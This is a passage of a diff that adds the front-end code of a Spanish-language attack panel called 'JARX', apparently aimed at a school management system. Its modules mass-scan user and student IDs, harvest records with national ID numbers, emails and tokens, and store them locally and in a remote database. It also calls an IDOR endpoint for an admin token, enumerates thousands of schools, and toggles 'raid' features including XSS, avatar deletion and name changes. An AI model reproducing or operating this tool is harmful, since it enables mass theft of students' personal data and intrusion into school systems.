+      :`<div class="card"><p>Sin estudiantes guardados.</p></div>`;
+    $("#eu-list").querySelectorAll("[data-sid]").forEach(e=>e.onclick=()=>run(()=>api("/api/users/"+e.dataset.sid,null,"GET").then(x=>x.ok?showProfile(x.data):toast("No encontrado","err"))));
+  });
+  $("#eu-go").onclick=load;$("#eu-q").addEventListener("input",load);load()};
+const USERS_STORE_KEY="jarx_store_v2";
+const UsersStore={
+  load(){try{return JSON.parse(localStorage.getItem(USERS_STORE_KEY)||'{"users":{}}')}catch{return{users:{}}}},
+  save(d){try{localStorage.setItem(USERS_STORE_KEY,JSON.stringify(d))}catch(e){console.error(e)}},
+  all(){return Object.values(this.load().users)},
+  get(id){return this.load().users[String(id)]||null},
+  has(id){return !!this.get(id)},
+  put(p){if(!p||!p.id)return null;const d=this.load();const rec={...p,_captured_at:new Date().toISOString()};
+    d.users[String(p.id)]=rec;this.save(d);return rec},
+  remove(id){const d=this.load();delete d.users[String(id)];this.save(d)},
+  clear(){this.save({users:{}})},
+  export(){return JSON.stringify(this.load(),null,2)},
+  import(text){const d=JSON.parse(text);if(!d||!d.users)throw Error("formato inválido");
+    const cur=this.load();Object.assign(cur.users,d.users);this.save(cur);return Object.keys(d.users).length},
+};
+let US_STOP=false;
+MODULES.users=()=>{
+  panel.innerHTML=`<div class="hero"><h3>Almacén de usuarios <span class="tag info">${UsersStore.all().length}</span></h3>
+    <p>Captura registros completos vía <code>/buscarusuario/{id}</code> y guárdalos localmente. Cada ID es clave única.</p></div>
+   <div class="card"><h3>Escanear</h3>
+     <label>Modo</label><select id="us-mode"><option value="range">Rango</option><option value="list">Lista</option><option value="single">Un ID</option></select>
+     <div id="us-rb" class="row"><div>${field("Desde",`<input type="number" id="us-a" value="1">`)}</div><div>${field("Hasta",`<input type="number" id="us-b" value="100">`)}</div></div>
+     <div id="us-lb" style="display:none">${field("IDs",`<input type="text" id="us-ids" placeholder="1, 42, 245">`)}</div>
+     <div id="us-sb" style="display:none">${field("ID",`<input type="number" id="us-one" value="1">`)}</div>
+     <div class="row"><div>${field("Workers",`<input type="number" id="us-w" value="3" min="1" max="8">`)}</div>
+     <div>${field("Delay ms",`<input type="number" id="us-d" value="60" min="0">`)}</div></div>
+     <label class="check"><input type="checkbox" id="us-skip" checked> Saltar ya guardados</label>
+     <div class="btn-row"><button class="btn green" id="us-go">ESCANEAR</button><button class="btn red" id="us-stop">Detener</button></div>
+     <div id="us-prog" class="hint"></div></div>
+   <div class="card"><h3>Filtros y acciones</h3>
+     <div class="row"><div>${field("Buscar",`<input type="text" id="us-q" placeholder="ID, login, cédula, nombre">`)}</div>
+     <div>${field("Orden",`<select id="us-sort"><option value="id">ID ↑</option><option value="id_desc">ID ↓</option><option value="login">login</option><option value="recent">reciente</option></select>`)}</div></div>
+     <div class="btn-row"><button class="btn ghost sm" id="us-exp">Exportar JSON</button><button class="btn ghost sm" id="us-imp">Importar JSON</button>
+     <button class="btn ghost sm" id="us-cp">Copiar todo</button><button class="btn red sm" id="us-clr">Borrar todo</button></div>
+     <input type="file" id="us-file" accept=".json" style="display:none">
+   </div><div id="us-list"></div>`;
+  const sync=()=>{const m=$("#us-mode").value;$("#us-rb").style.display=m==="range"?"":"none";
+    $("#us-lb").style.display=m==="list"?"":"none";$("#us-sb").style.display=m==="single"?"":"none"};
+  $("#us-mode").onchange=sync;sync();
+  const renderList=()=>{
+    const q=$("#us-q").value.toLowerCase().trim(),s=$("#us-sort").value;
+    let all=UsersStore.all().filter(u=>!q||[u.id,u.login,u.cedulausu,u.emailusu,u.nombresusu,u.apellidosusu]
+      .some(v=>String(v||"").toLowerCase().includes(q)));
+    if(s==="id_desc")all.sort((a,b)=>b.id-a.id);else if(s==="login")all.sort((a,b)=>String(a.login||"").localeCompare(String(b.login||"")));
+    else if(s==="recent")all.sort((a,b)=>String(b._captured_at||"").localeCompare(String(a._captured_at||"")));
+    else all.sort((a,b)=>a.id-b.id);
+    $("#us-list").innerHTML=all.length?`<div class="group">`+all.map(u=>`<div class="row-cell" data-id="${u.id}" style="cursor:pointer">
+      <span class="cell-ico">${u.id}</span><span class="cell-body"><span class="cell-title">${esc(u.login||"(sin login)")} · ${esc(u.nombresusu||"")} ${esc(u.apellidosusu||"")}</span>
+      <span class="cell-sub">CI ${esc(u.cedulausu||"—")} · perfil ${u.idperfil??"—"}</span></span>
+      ${u.token?'<span class="tag bad">TOKEN</span>':""}</div>`).join("")+`</div>`:`<div class="card"><p>Sin usuarios guardados.</p></div>`;
+    $("#us-list").querySelectorAll("[data-id]").forEach(e=>e.onclick=()=>showProfile(UsersStore.get(e.dataset.id)));
+  };
+  $("#us-q").oninput=renderList;$("#us-sort").onchange=renderList;
+  $("#us-exp").onclick=()=>{const b=new Blob([UsersStore.export()],{type:"application/json"});const a=document.createElement("a");
+    a.href=URL.createObjectURL(b);a.download="users_store.json";a.click();toast("Exportado","ok")};
+  $("#us-imp").onclick=()=>$("#us-file").click();
+  $("#us-file").onchange=async e=>{const f=e.target.files[0];if(f){try{const n=UsersStore.import(await f.text());toast(n+" importados","ok");renderList()}catch{toast("JSON inválido","err")}}};
+  $("#us-cp").onclick=()=>navigator.clipboard.writeText(UsersStore.export()).then(()=>toast("Copiado","ok"));
+  $("#us-clr").onclick=()=>{UsersStore.clear();renderList();toast("Borrado local (Neon intacto)","info")};
+  $("#us-stop").onclick=()=>{US_STOP=true;toast("Deteniendo…","info")};
+  $("#us-go").onclick=()=>run(async()=>{
+    const m=$("#us-mode").value,w=Math.min(12,Math.max(1,+$("#us-w").value||8));
+    const body={workers:w};
+    if(m==="range"){body.start=+$("#us-a").value;body.end=+$("#us-b").value}
+    else if(m==="list")body.ids=$("#us-ids").value.trim();
+    else body.ids=[$("#us-one").value.trim()];
+    $("#us-prog").textContent="Escaneando y guardando en Neon…";
+    const r=await api("/api/users/scan-fast",body);
+    if(!r.ok)return toast(r.error||"Error","err");
+    (r.users||[]).forEach(u=>{try{UsersStore.put(u)}catch{}});
+    $("#us-prog").textContent=`${r.saved}/${r.total} guardados en Neon · UE ${r.ue} · vault ${r.vault}`;
+    renderList();toast(`${r.saved}/${r.total} guardados`,"ok");
+  },"Escaneando…");
+  renderList();
+};
+MODULES.raid=()=>{panel.innerHTML=hint("Cadenas guiadas.")+field("Cadena",`<select id="ra-s"><option value="admin">Token admin</option><option value="check">Revisión</option></select>`)+
+  `<button class="btn" id="ra-go">Ejecutar</button>`+resBox();
+  $("#ra-go").onclick=()=>run(async()=>{
+    if($("#ra-s").value==="admin"){const r=await api("/api/idor/user",{id:1});showResult(pretty(r.parsed||r))}
+    else showResult(pretty(await api("/api/probe/headers",{})));
+  })};
+/* admin modules */
+const adminBanner=(t)=>`<div class="admin-banner"><span>ADMIN · ${t}</span><span class="ab-line"></span><span>JARX</span></div>`;
+MODULES.admin_requests=()=>{panel.innerHTML=adminBanner("SOLICITUDES")+hint("Aprueba o rechaza solicitudes de acceso.")+
+  `<button class="btn ghost sm" id="ar-r">Actualizar</button><div id="ar-l"></div>`;
+  const load=()=>run(async()=>{const r=await api("/api/admin/requests",null,"GET");
+    $("#ar-l").innerHTML=(r.requests||[]).map(u=>`<div class="card"><h3>#${u.id} ${esc(u.username)}
+      <span class="tag ${u.status==="pending"?"warn":u.status==="approved"?"ok":"bad"}">${u.status}</span></h3>
+      <p>${esc(u.nombre)} ${esc(u.apellido)} · ${esc(u.grado)}</p>
+      ${u.status==="pending"?`<div class="btn-row"><button class="btn green" data-ap="${u.id}">ACEPTAR</button><button class="btn red" data-dn="${u.id}">Rechazar</button></div>`:""}</div>`).join("")||`<div class="card"><p>Vacío.</p></div>`;
+    $("#ar-l").querySelectorAll("[data-ap]").forEach(b=>b.onclick=()=>run(async()=>{await api("/api/admin/requests/decide",{id:+b.dataset.ap,approve:true});load()}));
+    $("#ar-l").querySelectorAll("[data-dn]").forEach(b=>b.onclick=()=>run(async()=>{await api("/api/admin/requests/decide",{id:+b.dataset.dn,approve:false});load()}));
+  });$("#ar-r").onclick=load;load()};
+MODULES.admin_allowed=()=>{panel.innerHTML=adminBanner("PERMITIDOS")+`<button class="btn ghost sm" id="al-r">Actualizar</button><div id="al-l"></div>`;
+  const load=()=>run(async()=>{const r=await api("/api/admin/roles",null,"GET");
+    $("#al-l").innerHTML=`<div class="group">`+(r.users||[]).map(u=>`<div class="row-cell"><span class="cell-ico">U</span>
+      <span class="cell-body"><span class="cell-title">${esc(u.username)} <span class="tag info">${esc(u.role||"user")}</span></span>
+      <span class="cell-sub">${esc(u.nombre||"")} ${esc(u.apellido||"")}</span></span>
+      <button class="btn sm red" data-rev="${esc(u.username)}">Revocar</button></div>`).join("")+`</div>`;
+    $("#al-l").querySelectorAll("[data-rev]").forEach(b=>b.onclick=()=>run(async()=>{await api("/api/admin/allowed",{username:b.dataset.rev},"DELETE");load()}));
+  });$("#al-r").onclick=load;load()};
+MODULES.admin_admitted=()=>{panel.innerHTML=adminBanner("ADMITIDOS")+hint("Perfil, UE y rango de cada usuario permitido.")+
+  `<button class="btn ghost sm" id="ad-r">Actualizar</button><div id="ad-l"></div>
+   <div class="sheet-mask" id="ad-cf" style="z-index:800"><div class="sheet" style="max-width:420px"><div class="grabber"></div>
+   <h1>¿Estás seguro de subir el rango?</h1><p class="sub" id="ad-cs"></p>
+   <div class="btn-row"><button class="btn green" id="ad-yes">SÍ, CONFIRMAR</button><button class="btn ghost" id="ad-no">Cancelar</button></div></div></div>`;
+  let pend=null;
+  const apply=(u,role)=>run(async()=>{await api("/api/admin/roles",{username:u,role});toast(u+" → "+role,"ok");load()});
+  const load=()=>run(async()=>{const r=await api("/api/admin/admitted",null,"GET");
+    $("#ad-l").innerHTML=(r.users||[]).map(u=>`<div class="card"><h3>${esc(u.username)}
+      <span class="tag ${u.role==="admin"?"warn":u.role==="coadmin"?"info":"ok"}">${esc(u.role||"user")}</span></h3>
+      <p>${esc(u.nombre||"—")} ${esc(u.apellido||"—")} · ${esc(u.grado||"—")}<br>
+      Registro: ${esc(u.created_at)} · UE: <b>${esc(u.ue_name||u.ue||"—")}</b><br>
+      Actividad: ${esc(u.last_action||"—")} · ${esc(u.last_seen||"—")}</p>
+      <div class="row"><div>${field("Rango",`<select data-rk="${esc(u.username)}">${["user","ranger","coadmin","admin"]
+        .map(x=>`<option value="${x}" ${(u.role||"user")===x?"selected":""}>${x}</option>`).join("")}</select>`)}</div>
+      <div><button class="btn sm amber" data-ap="${esc(u.username)}">CAMBIAR RANGO</button></div></div></div>`).join("")||`<div class="card"><p>Vacío.</p></div>`;
+    $("#ad-l").querySelectorAll("[data-ap]").forEach(b=>b.onclick=()=>{
+      const u=b.dataset.ap,sel=$("#ad-l").querySelector(`[data-rk="${CSS.escape(u)}"]`),next=sel.value,cur=sel.dataset.cur;
+      if(RANK[next]>RANK[cur||"user"]){pend={u,next};$("#ad-cs").textContent=`${u}: ${cur||"user"} → ${next}`;$("#ad-cf").classList.add("show")}
+      else apply(u,next);
+    });
+  });
+  $("#ad-yes").onclick=()=>{if(pend){const p=pend;pend=null;$("#ad-cf").classList.remove("show");apply(p.u,p.next)}};
+  $("#ad-no").onclick=()=>{pend=null;$("#ad-cf").classList.remove("show")};
+  $("#ad-r").onclick=load;load()};
+MODULES.admin_roles=MODULES.admin_admitted;
+MODULES.admin_ues=()=>{panel.innerHTML=adminBanner("REGISTRO UE")+hint("UE registradas por /panel y escaneos.")+
+  `<div class="btn-row"><button class="btn green" id="ue-scan">ESCANEAR UE</button><button class="btn ghost" id="ue-r">Actualizar</button></div><div id="ue-l"></div>`;
+  const load=()=>run(async()=>{const r=await api("/api/admin/ues",null,"GET");
+    $("#ue-l").innerHTML=(r.ues||[]).map(u=>`<div class="card"><h3>${esc(u.ue_name||u.base)} <span class="tag info">×${u.hits}</span></h3>
+      <p style="font-family:var(--mono);font-size:11px">${esc(u.base)}<br>${esc(u.last_seen)}</p>
+      <button class="btn sm ghost" data-ue="${esc(u.base)}">Usar</button></div>`).join("")||`<div class="card"><p>Vacío.</p></div>`;
+    $("#ue-l").querySelectorAll("[data-ue]").forEach(b=>b.onclick=()=>{localStorage.setItem("jarx_ue",b.dataset.ue);api("/api/panel/target",{base:b.dataset.ue});syncUE();toast("UE fijada","ok")});
+  });
+  $("#ue-scan").onclick=()=>run(async()=>{const r=await api("/api/admin/ues/scan",{start:1,end:5000,workers:4});
+    showResult(pretty(r,4000));toast((r.imported||0)+" UEs","ok");load()},"Escaneando UEs…");
+  $("#ue-r").onclick=load;load()};
+MODULES.ues_scanned=()=>{panel.innerHTML=adminBanner("UTILIDADES")+`<div class="util-hero"><h3>Escanear Unidades Educativas</h3>
+  <p>Descubre UEs por cédula con <code>scan_ues.py</code>, exporta <code>UE.json</code> y regístralas en Neon.</p>
+  <div class="row">${field("Desde",`<input type="number" id="sc-a" value="1">`)}${field("Hasta",`<input type="number" id="sc-b" value="5000">`)}</div>
+  ${field("Workers (4–8 recomendado para 512MB)",`<input type="number" id="sc-w" value="4" min="1" max="8">`)}
+  <button class="btn green" id="sc-go">ESCANEAR COLEGIOS</button></div>
+  <div class="card"><h3>Importar UE.json</h3><input type="file" id="sc-f" accept=".json"><button class="btn" id="sc-imp">IMPORTAR</button></div>
+  ${field("Buscar UE",`<input type="text" id="sc-q">`)}<div id="sc-l"></div>`+resBox();
+  const load=()=>run(async()=>{const r=await api("/api/admin/ues",null,"GET");const q=$("#sc-q").value.toLowerCase().trim();
+    const rows=(r.ues||[]).filter(u=>!q||(u.ue_name||u.base).toLowerCase().includes(q));
+    $("#sc-l").innerHTML=rows.length?`<div class="group">`+rows.map(u=>`<div class="row-cell"><span class="cell-ico">UE</span>
+      <span class="cell-body"><span class="cell-title">${esc(u.ue_name||u.base)}</span><span class="cell-sub">${esc(u.base)}</span></span>
+      <button class="btn sm ghost" data-ue="${esc(u.base)}">Usar</button></div>`).join("")+`</div>`:`<div class="card"><p>Vacío.</p></div>`;
+    $("#sc-l").querySelectorAll("[data-ue]").forEach(b=>b.onclick=()=>{localStorage.setItem("jarx_ue",b.dataset.ue);api("/api/panel/target",{base:b.dataset.ue});syncUE();toast("UE fijada","ok")});
+  });
+  $("#sc-go").onclick=()=>run(async()=>{const r=await api("/api/admin/ues/scan",{start:+$("#sc-a").value,end:+$("#sc-b").value,
+    workers:Math.min(8,Math.max(1,+$("#sc-w").value))});showResult(pretty(r,6000));toast((r.imported||0)+" UEs","ok");load()},"Escaneando colegios…");
+  $("#sc-imp").onclick=()=>run(async()=>{const f=$("#sc-f").files[0];if(!f)return toast("Selecciona UE.json","err");
+    const r=await api("/api/admin/ues/import",{content:await f.text()});showResult(pretty(r));load()},"Importando…");
+  $("#sc-q").addEventListener("input",load);load()};
+MODULES.admin_users_activity=()=>{panel.innerHTML=adminBanner("ACTIVIDAD")+`<button class="btn ghost sm" id="ac-r">Actualizar</button><div id="ac-l"></div>`;
+  const load=()=>run(async()=>{const r=await api("/api/admin/users-activity",null,"GET");
+    $("#ac-l").innerHTML=`<div class="group">`+(r.activity||[]).map(a=>`<div class="row-cell"><span class="cell-ico">U</span>
+      <span class="cell-body"><span class="cell-title">${esc(a.username)} <span class="tag info">×${a.hits}</span></span>
+      <span class="cell-sub">${esc(a.last_action)} · ${esc(a.ue_base)}<br>${esc(a.last_seen)}</span></span></div>`).join("")+`</div>`;
+  });$("#ac-r").onclick=load;load()};
+MODULES.admin_raids=()=>{panel.innerHTML=adminBanner("RAIDS")+hint("Control maestro e individual de rangos/raids.")+resBox();
+  const load=()=>run(async()=>{const r=await api("/api/admin/raids",null,"GET");
+    const f=r.flags||{};panel.innerHTML+=`<div class="checklist">
+      <label><input type="checkbox" id="rm" ${r.allow_rangs_raids?"checked":""}><span class="switch"></span><span class="cl-name">Maestro</span></label>
+      ${["enum","delete","upload","debug","name","chains"].map(k=>`<label><input type="checkbox" data-rf="raid_${k}" ${f["raid_"+k]!==false?"checked":""}><span class="switch"></span><span class="cl-name">raid_${k}</span></label>`).join("")}
+    </div><button class="btn amber" id="rs">GUARDAR</button>`;
+    $("#rs").onclick=()=>run(async()=>{const b={allow_rangs_raids:$("#rm").checked};
+      document.querySelectorAll("[data-rf]").forEach(c=>b[c.dataset.rf]=c.checked);
+      showResult(pretty(await api("/api/admin/raids",b)));toast("Guardado","ok")});
+  });load()};
+MODULES.lockdown=()=>{panel.innerHTML=adminBanner("BLOQUEOS")+hint("Oculta secciones a no-admin.")+
+  `<div class="btn-row"><button class="btn ghost sm" id="lk-a">Bloquear todo</button><button class="btn ghost sm" id="lk-n">Desbloquear todo</button></div>
+   <div class="checklist" id="lk-c"></div><button class="btn" id="lk-s">GUARDAR</button>`;
+  const names={idor:"Ver usuario",bulk:"Enumerar",borrar:"Borrar avatares",upload:"Subir avatar",
+    name:"Cambiar nombres",mobile:"Token móvil",oracle:"Cédula",comms:"Bandeja",dece:"DECE",
+    users:"Users",ue_students:"Estudiantes por UE",xss:"XSS",route_xss:"Ruta XSS",web:"Petición libre"};
+  $("#lk-c").innerHTML=Object.entries(names).map(([k,v])=>`<label><input type="checkbox" data-lk="${k}" class="danger-sw" ${LOCKED.includes(k)?"checked":""}>
+    <span class="switch"></span><span class="cl-name">${v}</span></label>`).join("");
+  $("#lk-a").onclick=()=>document.querySelectorAll("[data-lk]").forEach(c=>c.checked=true);
+  $("#lk-n").onclick=()=>document.querySelectorAll("[data-lk]").forEach(c=>c.checked=false);
+  $("#lk-s").onclick=()=>run(async()=>{const s=[...document.querySelectorAll("[data-lk]")].filter(c=>c.checked).map(c=>c.dataset.lk);
+    await api("/api/lockdown",{sections:s});LOCKED=s;authUI();toast("Guardado","ok")})};
+MODULES.admin_settings=()=>{panel.innerHTML=adminBanner("AJUSTES")+field("Apagón global",`<select id="st-k"><option value="0">OFF</option><option value="1">ON</option></select>`)+
+  `<button class="btn amber" id="st-s">APLICAR</button>`+resBox();
+  $("#st-s").onclick=()=>run(()=>api("/api/admin/settings",{kill_switch:$("#st-k").value==="1"}).then(r=>showResult(pretty(r))))};
+MODULES.admin_audit=gen("/api/admin/audit","Actualizar",h=>adminBanner("REGISTRO")+h("Historial de actividad."));
+MODULES.admin_sessions=gen("/api/admin/sessions","Actualizar",h=>adminBanner("SESIONES")+h("Sesiones y trabajos activos."));
+MODULES.admin_killall=()=>{panel.innerHTML=adminBanner("EMERGENCIA")+
+  `<div class="btn-row"><button class="btn red" id="kk-go">PARAR TODO</button><button class="btn green" id="kk-off">DESACTIVAR APAGÓN</button></div>`;
+  $("#kk-go").onclick=()=>run(()=>api("/api/admin/killall",{}).then(r=>toast("Detenido","err")));
+  $("#kk-off").onclick=()=>run(()=>api("/api/admin/settings",{kill_switch:false}).then(()=>toast("Apagón off","ok")))};
+
+/* mobile drawer */
+function buildDrawer(){
+  const list=$("#mobile-drawer-list");if(!list)return;
+  let html="";document.querySelectorAll("nav .g").forEach(g=>{
+    html+=`<div class="g">${g.textContent}</div>`;let n=g.nextElementSibling;
+    while(n&&n.tagName==="BUTTON"){const m=n.dataset.mod;
+      if(n.classList.contains("admin-only")&&!IS_ADMIN){n=n.nextElementSibling;continue}
+      html+=`<button data-mod="${m}" class="${n.classList.contains("locked")?"locked":""}">${n.textContent}</button>`;
+      n=n.nextElementSibling;
+    }
+  });list.innerHTML=html;
+  list.querySelectorAll("button[data-mod]").forEach(b=>b.onclick=()=>{
+    if(b.classList.contains("locked"))return;$("#mobile-drawer").classList.remove("show");go(b.dataset.mod)});
+}
+document.querySelectorAll("nav button").forEach(b=>b.onclick=()=>go(b.dataset.mod));
+document.querySelectorAll("#mobile-bar button").forEach(b=>b.onclick=()=>{
+  const t=b.dataset.tab;
+  if(t==="more"){buildDrawer();$("#mobile-drawer").classList.add("show");return}
+  go(t);
+});
+$("#mobile-drawer").onclick=e=>{if(e.target.id==="mobile-drawer")$("#mobile-drawer").classList.remove("show")};
+
+/* init */
+(async()=>{
+  syncUE();authUI();
+  if(location.pathname==="/panel"&&!localStorage.getItem("jarx_ue_ready")){
+    $("#login-mask").classList.remove("show");$("#panel-setup-mask").classList.add("show");
+    if(localStorage.getItem("jarx_ue"))$("#ps-url").value=localStorage.getItem("jarx_ue");
+  }
+  const boot=async()=>{
+    const r=await api("/api/status",null,"GET");
+    if(!r.ok)return;
+    const adm=!!r.admin||localStorage.getItem("jarx_admin")==="1";
+    IS_ADMIN=adm;ROLE=r.role||(adm?"admin":"user");LOCKED=r.locked||[];
+    if(!adm&&localStorage.getItem("jarx_admin")==="1")localStorage.removeItem("jarx_admin");
+    const l=await api("/api/lockdown",null,"GET");
+    if(l.ok){LOCKED=l.sections||[];SETTINGS=l.settings||{};
+      ALLOW_RAIDS=!!l.allow_rangs_raids;RAID_FLAGS=l.raid_flags||{}}
+    authUI();if(r.authed||adm)go("home");
+  };
+  await boot();
+  setInterval(async()=>{const r=await api("/api/status",null,"GET");
+    if(r.ok&&r.admin){IS_ADMIN=true;ROLE="admin";authUI()}},60000);
+})();
+</script>
+</body>
+</html>
